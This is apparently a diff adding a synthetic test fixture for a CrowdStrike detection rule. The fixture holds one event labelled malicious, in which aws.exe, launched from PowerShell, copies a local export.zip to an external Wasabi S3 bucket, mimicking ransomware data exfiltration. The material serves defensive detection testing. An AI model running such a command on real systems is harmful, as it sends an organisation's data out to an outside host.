@@ -1,0 +1,23 @@
+{
+  "synthetic": true,
+  "source": "synthetic; https://ransom-isac.org/blog/eclipse-ransomware-an-affiliates-directory/ ; https://docs.wasabi.com/docs/how-do-i-use-aws-cli-with-wasabi ; https://docs.aws.amazon.com/sdkref/latest/guide/feature-ss-endpoints.html ; https://github.com/CrowdStrike/logscale-community-content/blob/main/Queries-Only/Helpful-CQL-Queries/ProcessRollup2%20Curation.md",
+  "platform": "crowdstrike",
+  "table": "ProcessRollup2",
+  "label": "malicious",
+  "variant": "aws s3 cp with a space-separated --endpoint-url",
+  "expect_alert": true,
+  "result": "not run (no LogScale runner in this repo). Python mirror of the rule logic applied to these events: alert, matches expectation",
+  "events": [
+    {
+      "_table": "ProcessRollup2",
+      "@timestamp": "2026-12-02T01:10:00Z",
+      "aid": "synthetic-aid-fs02",
+      "ComputerName": "FS02",
+      "event_platform": "Win",
+      "ImageFileName": "\\Device\\HarddiskVolume3\\Program Files\\Amazon\\AWSCLIV2\\aws.exe",
+      "CommandLine": "aws s3 cp C:\\Data\\export.zip s3://bk-0806/ --endpoint-url https://s3.eu-central-1.wasabisys.com",
+      "ParentBaseFileName": "powershell.exe",
+      "UserName": "FS02$"
+    }
+  ]
+}
